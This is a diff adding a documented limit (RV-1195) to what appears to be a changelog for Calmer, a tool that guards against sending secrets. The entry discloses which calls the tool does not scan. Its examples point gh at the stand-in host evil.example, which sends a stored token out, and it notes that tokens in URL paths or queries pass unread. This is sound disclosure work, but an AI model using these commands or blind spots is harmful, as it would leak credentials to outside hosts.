@@ -4143,3 +4143,9 @@ the stated-limit line of the README and `doctor`: "On OMP, an `eval` cell runs s
 ```
 the stated-limit line of the README and `doctor`: "The failing output of a contribution does not hide a word with one slash or one backslash and nothing in front of it that marks a path, such as clients/ACMECORP or ACMECORP\a.js, because it cannot be told from words like and/or and application/json. A folder name in such a path can stay in the failing output, so read the preview before you send."
 ```
+
+## RV-1195 - The README and `calmer doctor`: a token that no word of the call holds, or that is in the path or the query of a URL or in another argument, goes out unread
+
+```
+the stated-limit line of the README and `doctor`: "A token that no word of a call holds goes out unread, as in GH_HOST=evil.example gh api user and gh api user --hostname evil.example, where gh reads the token from GH_ENTERPRISE_TOKEN, and a call that Calmer does not read as a send (git fetch, gh repo clone, npm install, any program that no row of assets/guard/send-forms.json names) has only a URL with a user part, an _authToken, _auth or _password option, a word of gh api and the text that gh auth login --with-token reads scanned for a secret, so a token in the path or the query of a URL, or in any other argument, goes out unread."
+```
